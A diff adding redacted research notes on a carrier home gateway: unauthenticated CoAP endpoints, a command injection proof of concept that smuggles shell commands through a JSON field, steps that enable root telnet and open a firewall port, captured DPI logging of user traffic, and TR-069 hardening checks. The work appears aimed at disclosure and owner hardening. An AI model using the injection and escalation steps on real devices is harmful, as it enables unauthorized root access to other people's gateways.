@@ -1,0 +1,106 @@
+REDACTED OBSERVATION SNAPSHOTS
+==============================
+All serial numbers, MAC addresses, IP addresses, subscriber IDs, VLAN IDs,
+passwords and carrier account names have been replaced with <REDACTED>.
+Timestamps are from the device's unset RTC (1970) and are shown as-is.
+
+--- 1. CoAP resource discovery (unauthenticated) ---
+
+GET coap://<DEVICE>/.well-known/core
+
+  </qlink>;rt="...", </qlink/ack>, </qlink/queryGwExt>, </qlink/request>,
+  </qlink/searchgw>, </qlink/regist>, </qlink/netinfo>, </qlink/wlantest>,
+  </gw/query/config>, </gw/query/DiagnotorConnection>, </basic/regist>, ...
+
+GET coap://<DEVICE>/qlink/queryGwExt
+  -> JSON containing: SoftwareVersion=V2.3.0P1Txx;<redacted>;2.6.1-230712,
+     SN=<REDACTED>, MAC=<REDACTED>
+
+--- 2. Command injection PoC ---
+
+POST coap://<DEVICE>/qlink/wlantest
+payload: {"LinuxOrder":"echo PWNED"}
+response: PWNED
+
+POST coap://<DEVICE>/qlink/wlantest
+payload: {"LinuxOrder":"id"}
+response: uid=<osgi-uid>(osgi) gid=0(root) groups=0(root)
+
+Note: responses larger than ~512 bytes were unreliable; commands wrote output
+to a temp file and read it back in small dd chunks.
+
+--- 3. Privilege escalation (supported config mechanism) ---
+
+$ sendcmd 1 DB set TelnetCfg 0 Lan_Enable 1
+$ sendcmd 1 DB set TelnetCfg 0 TSLan_UPwd '<redacted>'
+$ sendcmd 1 DB set PortControl 3 PortEnable 1     # firewall pin, critical
+$ sendcmd 1 DB save
+$ sendcmd -pc kill <old-telnetd-pid>             # supervisor reloads config
+
+$ telnet <DEVICE>
+  Login: root
+  Password: <redacted>
+  # id
+  uid=0(root) gid=0(root)
+
+--- 4. DPI plugin capture (observed over 50 seconds) ---
+
+File: /usr/plugin/bundlecache/bundle<id>/data/config/com/chinamobile/
+      smartgateway/cmccdpi/SetMsgConfig.config
+
+  Observation A:
+    Event: NOTIFY_HTTP_TRAFFIC_PROCESS
+    RequestLine: "GET /generate_204 HTTP/1.1"
+    User-Agent: "<browser UA redacted>"
+
+  Observation B (~45 s later):
+    Event: NOTIFY_HTTP_TRAFFIC_PROCESS
+    RequestLine: "POST /mmtls/<hex> HTTP/1.1"
+    User-Agent: "<messenger UA redacted>"
+
+After the plugin was disabled, the file mtime and content stayed unchanged for
+50+ seconds (verified twice).
+
+--- 5. Anti-fraud bundle identity ---
+
+/usr/plugin/bdl/com.chinamobile.smartgateway.cmccdpi.jar
+  -> /usr/java/bundle/com.chinamobile.smartgateway.cmccdpi.<variant>.jar
+
+OSGi bundle symbolic name: com.chinamobile.smartgateway.cmccdpi
+Version: (redacted)
+
+Reporting endpoints found in the JAR:
+  /rest/cmcc_softprobe/home_gateway/realtime
+  /rest/cmcc_softprobe/home_gateway/periodicmessage
+  /rest/cmcc_softprobe/home_gateway/bootmessage
+  /rest/cmcc_softprobe/home_gateway/alarm
+  /rest/cmcc_softprobe/home_gateway/checkaddress
+
+Destination host list: <REDACTED>
+
+--- 6. TR-069 state (before hardening) ---
+
+MgtServer table:
+  URL                 = <REDACTED carrier ACS>
+  PeriodicInformEnable = 1
+  PeriodicInformInterval = ~20 h
+  ConnectionRequestURL = <REDACTED>
+  Tr069Enable          = 1
+
+WAN connections:
+  <id>_TR069_R_VID_<redacted>     ConnType=1 (routed)
+  <id>_INTERNET_B_VID_<redacted>  ConnType=4 (bridge)  <-- user WAN
+  <id>_VOIP_R_VID_<redacted>      ConnType=1 (routed)
+
+--- 7. Hardening verification (final) ---
+
+MgtServer:
+  Tr069Enable=0, PeriodicInformEnable=0, URL=http://127.0.0.1:9/...
+  ConnectionRequestURL=""
+
+$ netstat -lnt | grep 58000   -> no listener
+$ ps | grep tr069d            -> no process (binary renamed to *.disabled)
+$ ls /usr/plugin/bdl/ | grep cmccdpi  -> symlink recreated by supervisor but
+     OSGi cache removed and config dir chmod 555; DPI did not resume
+$ ls -ld .../cmccdpi          -> dr-xr-xr-x (read-only)
+$ id (telnet)                 -> uid=0(root) gid=0(root)  # password changed
